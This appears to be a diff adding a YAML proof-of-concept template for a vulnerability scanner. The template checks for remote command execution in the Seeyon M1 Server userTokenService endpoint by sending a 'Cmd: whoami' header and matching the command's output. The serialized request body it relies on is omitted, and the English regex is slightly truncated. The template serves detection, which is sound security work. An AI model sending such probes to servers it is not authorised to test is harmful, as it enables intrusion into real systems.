@@ -1,0 +1,68 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3207
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /esn_mobile_pns/service/userTokenService
+    Headers: |-
+      Cmd: whoami
+      Content-Type: application/x-www-form-urlencoded
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: '[A-Za-z0-9_.-]+\\[A-Za-z0-9_.-]+'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA M1-server远程命令执行漏洞
+    Description: "致远M1移动协同办公管理软件，可以实现在任何时间、任何地点、任何环境都能让用户“轻松、便捷、高效”完成工作。同时，还可以实现PC端、移动端、web端，三端合一，无缝实时覆盖，实现管理无中断。致远 M1 Server userTokenService 存在远程命令执行漏洞，攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个服务器系统。\n按预期响应特征判定：响应包含特征串「[A-Za-z0-9_.-]+\\\\[A-Za-z0-9_.-]+」即判定。 依据：截图取证：1693275393867-455975.png 中可见 POST /esn_mobile_pns/service/userTokenService HTTP/1.1，请求头 Cmd: whoami，请求体 {{base64dec(r00ABXNyABFqYXZhLnV0aWwuSGFzaFNldA...（Spring HttpInvoker 序列化数据，无法逐字转写）；响应 200 OK（23字节）回显 whoami 输出 \n响应特征随版本/部署变化时漏报；命中后建议人工复核确认。"
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: '"M1-Server 已启动" - 登录页面'
+  en:
+    Name: Seeyon Remote Command Execution (Echo)
+    Description: |-
+      Judged by expected response signature: "[A-Za-z0-9_.-]+\\[A-Za-z0-9_.-".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Seeyon
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/rugl26c9kundagk3
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
